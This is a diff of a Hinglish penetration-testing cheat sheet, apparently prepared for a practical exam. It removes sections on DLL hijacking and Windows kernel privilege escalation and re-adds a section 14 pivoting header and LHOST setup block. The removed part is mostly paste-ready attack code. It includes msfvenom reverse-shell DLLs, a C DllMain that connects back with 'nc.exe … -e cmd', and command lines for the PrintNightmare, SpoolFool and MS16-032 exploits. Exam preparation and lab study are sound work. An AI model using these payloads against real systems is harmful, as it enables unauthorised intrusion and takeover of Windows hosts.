-#      trigger karo — is file me koi generic trigger record nahi hai.
-#   4. Cleanup: sc stop Capcom; sc delete Capcom; driver file hatao.
-</code></pre></details><details id="ref-13-21-dll-hijacking"><summary>📂 13.21 DLL Hijacking</summary><pre class="ref-code"><code class="language-bash"># ── MISSING DLL OPPORTUNITIES DHOONDHO ──
-# Windows par Procmon use karo: Result=NAME NOT FOUND + path me .dll filter karo
-# Ya winpeas output use karo jo PATH me writable directories list karta hai
-
-# ── MALICIOUS DLL BANAO ──
-# Kali par pre-flight (asli values):
-#   export LHOST=$(ip -4 addr show tun0 2&gt;/dev/null | grep -oP "inet \K[0-9.]+" | head -n 1); export LPORT=4444; echo $LHOST $LPORT
-# Output DLL ka naam exactly wahi hona chahiye jo missing DLL Procmon ne dhoondhi —
-# `missing.dll` asli DLL naam nahi hai aur kabhi load nahi hogi.
-# <MISSING_DLL_NAME> ko Procmon ke exact NAME NOT FOUND filename se badlo, phir
-# DLL us writable searched directory me rakho jo Procmon ne dikhayi (aam taur par
-# application directory — neeche wala search-order note dekho):
-msfvenom -p windows/shell_reverse_tcp LHOST=$LHOST LPORT=$LPORT -f dll -o <MISSING_DLL_NAME>.dll
-
-# C template (zyada reliable):
-# Purana heredoc QUOTED tha (<< 'EOF'), isliye shell ne generation time par
-# $LHOST / $LPORT expand NAHI kiya — aur DLL Windows par chalti hai, jahan $LHOST
-# variable hai hi nahi. Compiled DLL ne literally `nc.exe $LHOST $LPORT` try kiya.
-# UNQUOTED heredoc use karo taaki $LHOST/$LPORT generation time par KALI par expand hon,
-# aur compile karne se pehle generated file me baked-in values verify karo:
-cat &gt; evil.c &lt;&lt; EOF
-#include &lt;windows.h&gt;
-BOOL APIENTRY DllMain(HMODULE h, DWORD reason, LPVOID reserved) {
-    if (reason == DLL_PROCESS_ATTACH)
-        system("cmd /c \"C:\\Users\\Public\\nc.exe $LHOST $LPORT -e cmd\"");
-    return TRUE;
-}
-EOF
-grep -F 'nc.exe' evil.c   # LITERAL Kali IP aur port dikhna chahiye, e.g. nc.exe 10.10.14.5 4444 — agar ab bhi $LHOST dikhe, to ruko aur expansion fix karo
-x86_64-w64-mingw32-gcc -shared -o &lt;MISSING_DLL_NAME&gt;.dll evil.c -lws2_32
-# (Alternative: heredoc quoted rakho aur #define ya placeholder ko
-# compile karne se pehle haath se literal IP:port se badlo — wahi rule: DLL me
-# literal values hone chahiye, kabhi $LHOST nahi.)
-
-# DLL SEARCH ORDER (Windows) — SafeDllSearchMode par depend karta hai:
-# SafeDllSearchMode ON (modern Windows par default):
-# 1. Application directory  ← sabse aam hijack location
-# 2. System32 (C:\Windows\System32)
-# 3. System directory (C:\Windows\System, 16-bit)
-# 4. Windows directory (C:\Windows)
-# 5. Current directory
-# 6. PATH directories
-# SafeDllSearchMode OFF: current directory #2 par chali jati hai, application
-# directory ke theek baad. Use check karo:
-#   reg query "HKLM\SYSTEM\CurrentControlSet\Control\Session Manager" /v SafeDllSearchMode
-#   (1 = on, 0 = off)
-# KnownDLLs order ki parwah kiye bina hamesha System32 se load hoti hain —
-# HKLM\SYSTEM\CurrentControlSet\Control\Session Manager\
-# KnownDLLs ke neeche listed DLL is tareeke se hijack nahi ho sakti; load assume karne se pehle check karo.
-# Primary check Procmon hai, ye list nahi — filter karo:
-#   Result is NAME NOT FOUND AND Path ends with .dll
-# (plus Process Name = target process). Sirf writable searched location me
-# missing DLL hi asli candidate hai.
-</code></pre></details><details id="ref-13-22-windows-kernel-cves"><summary>📋 13.22 Windows Kernel CVEs</summary><pre class="ref-code"><code class="language-powershell"># ── PEHLE PATCH LEVEL CHECK KARO — KERNEL/CVE AAKHRI RAASTA HAI ──
-# Kisi PoC se PEHLE exact build + installed hotfixes confirm karo (upar wala Get-HotFix).
-# Akela version match exploitability prove nahi karta, aur
-# kernel ya driver PoC host crash kar sakta hai — doosri shell kholo aur
-# pehle proof save karo. Sirf Get-HotFix: WMIC naye Windows par deprecated ya absent hai.
-systeminfo | findstr /B /C:"OS Name" /C:"OS Version" /C:"System Type"
-powershell -NoProfile -Command "Get-HotFix | Sort-Object InstalledOn -Descending | Select-Object -First 20 HotFixID,InstalledOn"
-
-# ── WATSON / SHERLOCK ──
-# Automated pass (Watson) ke liye 13.1 aur manual checks ke liye 13.16 dekho —
-# yahan dobara list nahi kiye. Sherlock DEPRECATED aur unmaintained hai — iske badle
-# Watson / PrivescCheck use karo. Agar chalana hi hai, to sirf local copy dot-source karo
-# (plain HTTP par kabhi IEX nahi) aur pehle uska hash check karo:
-#   &amp; { . .\Sherlock.ps1; Find-AllVulns }
-
-# ── KEY EXPLOITS ──
-# $TARGET = test ho raha host (enumeration notes se target IP):
-#   export TARGET='<target-ip>'   (Kali) — $TARGET neeche aur AD chain me use hota hai.
-# MS16-032 — Win7-10 / 2008-2012R2:
-# Script pehle download ya dot-source karo — Invoke-MS16032 tab tak exist nahi karta jab tak
-# MS16-032 script target par dot-source na ho jaye (use transfer karo, §15.2):
-#   &amp; { . .\Invoke-MS16032.ps1 }
-Invoke-MS16032 -Application cmd.exe -commandline "/c whoami"  # pehle primitive validate karo; persistent account creation se bacho
-
-# CVE-2021-1675 / CVE-2021-34527 — PrintNightmare: REMOTE / AD path hai,
-# local privesc NAHI. Ye remote host ya DC par Print Spooler par attack karta hai — use
-# AD chain se chalao, local kernel exploit ke roop me nahi. Pehle exact affected
-# build, patches, aur Spooler state verify karo:
-# PrintNightmare ko PoC script AUR evil.dll serve karta SMB share chahiye — is
-# section me dono me se koi exist nahi karta. Pehle CVE-2021-1675.py download karo, phir
-# share set up karo (§15.1: impacket-smbserver share /tmp/share) aur evil.dll banao:
-#   msfvenom -p windows/x64/shell_reverse_tcp LHOST=$LHOST LPORT=$LPORT -f dll -o /tmp/share/evil.dll
-python3 CVE-2021-1675.py "$DOMAIN/$AUTH_USER@$TARGET" -dc-ip "$DC_IP" "\\$LHOST\share\evil.dll"  # :password chhodo; PoC ka interactive prompt prefer karo
-
-# CVE-2020-0796 — SMBGhost (Win10 1903/1909 — 2004+ nahi):
-# Sirf local LPE (remote nahi — versions confuse mat karo)
-
-# CVE-2022-21999 — SpoolFool (Print Spooler wala Win10/Server):
-# Pehle evil.dll banao (is section me woh kabhi bani hi nahi):
-#   (Kali) msfvenom -p windows/shell_reverse_tcp LHOST=$LHOST LPORT=$LPORT -f dll -o /tmp/evil.dll
-#   Use target par transfer karo (§15.2) SpoolFool.exe ke paas, phir:
-.\SpoolFool.exe -dll evil.dll
-</code></pre></details><hr/><blockquote><p><strong>Phase 5 — Move</strong> (pivot, transfer, execution). Is app me har jagah ek hi canonical phase name use hota hai: <strong>Move</strong>. “Pivot, transfer, execute” is phase me kya-kya aata hai, uski description hai — ye koi doosra phase name nahi hai. External links sirf exam se pehle ke liye hain; exam-day ki har cheez is app me offline hai.</p></blockquote><h2 id="ref-14-lateral-movement-pivoting">14. LATERAL MOVEMENT &amp; PIVOTING (ek host se doosre host tak jaana)</h2><blockquote><p><strong>2026 ka rule:</strong> har pivot tumhari attack surface badal deta hai. Ye mat maano ki purana network view ab bhi waisa hi hai — dobara enumeration karo.</p><p><strong>Pivoting ke liye Metasploit bilkul use NAHI karna hai</strong> — sirf Ligolo/Chisel/SSH/socat use karo (exam rules dekho).</p></blockquote><details id="ref-14-0-setup-once-before-any-pivot" open><summary>🧰 14.0 Setup Ek Baar — Kisi Bhi Pivot, Transfer, ya Callback Se Pehle</summary><p><strong>Ye block sabse pehle chalao.</strong> Har <code>$VARIABLE</code> neeche §14–§16 me waise ka waisa (verbatim) use hota hai; iske bina is file ki koi cheez paste karke kaam nahi karegi.</p><pre class="ref-code"><code class="language-bash"># Attack interface: tun0 aam hai; agar tumhara alag hai, to LHOST manually set karo.
+</code></pre><p>Agar <strong>privileged context + control + trigger</strong> teeno present nahi hain, to enumeration jaari rakho.</p></details><blockquote><p><strong>Phase 5 — Move</strong> (pivot, transfer, execution). Is app me har jagah ek hi canonical phase name use hota hai: <strong>Move</strong>. “Pivot, transfer, execute” is phase me kya-kya aata hai, uski description hai — ye koi doosra phase name nahi hai. External links sirf exam se pehle ke liye hain; exam-day ki har cheez is app me offline hai.</p></blockquote><h2 id="ref-14-lateral-movement-pivoting">14. LATERAL MOVEMENT &amp; PIVOTING (ek host se doosre host tak jaana)</h2><blockquote><p><strong>2026 ka rule:</strong> har pivot tumhari attack surface badal deta hai. Ye mat maano ki purana network view ab bhi waisa hi hai — dobara enumeration karo.</p><p><strong>Pivoting ke liye Metasploit bilkul use NAHI karna hai</strong> — sirf Ligolo/Chisel/SSH/socat use karo (exam rules dekho).</p></blockquote><details id="ref-14-0-setup-once-before-any-pivot" open><summary>🧰 14.0 Setup Ek Baar — Kisi Bhi Pivot, Transfer, ya Callback Se Pehle</summary><p><strong>Ye block sabse pehle chalao.</strong> Har <code>$VARIABLE</code> neeche §14–§16 me waise ka waisa (verbatim) use hota hai; iske bina is file ki koi cheez paste karke kaam nahi karegi.</p><pre class="ref-code"><code class="language-bash"># Attack interface: tun0 aam hai; agar tumhara alag hai, to LHOST manually set karo.
 export LHOST=$(ip -4 addr show tun0 2&gt;/dev/null | grep -oP "inet \K[0-9.]+" | head -n 1)
 echo "LHOST=$LHOST"
 export LPORT=4444
